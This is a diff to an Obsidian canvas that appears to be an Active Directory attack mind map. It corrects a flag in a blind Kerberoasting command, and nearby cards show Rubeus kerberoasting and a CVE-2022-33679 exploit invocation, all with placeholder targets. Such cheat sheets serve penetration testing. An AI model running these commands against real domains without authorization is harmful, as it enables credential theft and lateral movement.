@@ -11,7 +11,7 @@
 		{"id":"4baef98180ab5097","type":"file","file":"INTERACTIVE-MAP.canvas","x":-3000,"y":68,"width":920,"height":600},
 		{"id":"052ef7d2cac30d99","type":"text","text":"# CREDENTIALS FOUND","x":-83,"y":-162,"width":383,"height":53,"color":"4"},
 		{"id":"95ea4eaae847bf66","type":"text","text":"# HASH  FOUND (ASREP)","x":-83,"y":305,"width":383,"height":50,"color":"2"},
-		{"id":"9e979a56078c4ef0","type":"text","text":"# Blind Kerberoasting\n\n>[!info] Theory\n>- 404 not found\n\n```shell\n🟣 GetUserSPNs.py -no-preauth '<asrep_user>' -userfile '<username_list>' -dc-host '<dc_ip>' '<domain>'/\n🔵 Rubeus.exe kerberoast /domain:'<domain>' /dc:'<dc_ip>' /nopreauth:'<asrep_user>' /spns:'<users.list>'\n```","x":-601,"y":560,"width":1036,"height":300},
+		{"id":"9e979a56078c4ef0","type":"text","text":"# Blind Kerberoasting\n\n>[!info] Theory\n>- 404 not found\n\n```shell\n🟣 GetUserSPNs.py -no-preauth '<asrep_user>' -usersfile '<username_list>' -dc-host '<dc_ip>' '<domain>'/\n🔵 Rubeus.exe kerberoast /domain:'<domain>' /dc:'<dc_ip>' /nopreauth:'<asrep_user>' /spns:'<users.list>'\n```","x":-601,"y":560,"width":1036,"height":300},
 		{"id":"672a0838363045ac","type":"text","text":"# 💥 CVE-2022-33679\n>[!info] Theory\n>- https://www.login-securite.com/blog/analyse-et-poc-de-la-cve-2022-33679\n\n```bash\n ⚪ python3 CVE-2022-33679.py '<domain>'/'<user>' '<target>'\n```","x":-601,"y":907,"width":1036,"height":273},
 		{"id":"be76f92c8ea52cd7","type":"text","text":"# HASH  FOUND (TGS)","x":520,"y":685,"width":340,"height":50,"color":"2"},
 		{"id":"37d8ef8eb74b8088","type":"text","text":"# LATERAL MOVE (PTT)","x":520,"y":1019,"width":371,"height":50,"color":"6"},
